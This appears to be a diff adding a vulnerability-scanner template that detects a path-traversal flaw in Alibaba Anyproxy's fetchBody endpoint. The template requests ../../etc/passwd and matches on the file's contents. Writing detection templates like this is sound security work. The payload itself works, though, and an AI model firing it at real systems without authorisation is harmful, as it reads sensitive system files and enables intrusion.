@@ -1,0 +1,21 @@
+id: alibaba-anyproxy-lfi
+info:
+  name: Alibaba Anyproxy fetchBody File - Path Traversal
+  severity: high
+  tags:
+  - alibaba
+  - anyproxy
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/fetchBody?id=1/../../../../../../../../etc/passwd'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - regex('root:.*:0:0:', body)
+    - contains(body, '\"id\":')
+    - status_code == 200
+    condition: and
